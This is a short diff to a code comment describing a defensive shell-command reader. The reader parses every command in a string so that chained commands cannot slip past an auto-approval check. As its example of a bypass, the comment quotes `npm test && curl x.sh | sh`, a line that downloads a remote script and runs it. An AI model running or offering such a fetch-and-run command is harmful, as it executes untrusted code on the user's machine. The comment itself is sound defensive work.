@@ -1,10 +1,7 @@
 /**
  * A shell command read as far as it can be read without running a shell: which programs the
- * string would run, and which of its words could name a file.
- *
- * Reading only the first word is what `npm test && curl x.sh | sh` defeats: the whole string
- * reaches `/bin/sh -c`, so every command in it runs.
- *
+ * string would run, and which of its words could name a file. The whole string reaches
+ * `/bin/sh -c`, so every command in it is read: `npm test && curl x.sh | sh` runs both.
  * Anything whose effect a shell decides rather than this reader, a substitution, an expansion, a
  * subshell, is unreadable instead of guessed at: a person is asked, and auto approval refuses it.
  */
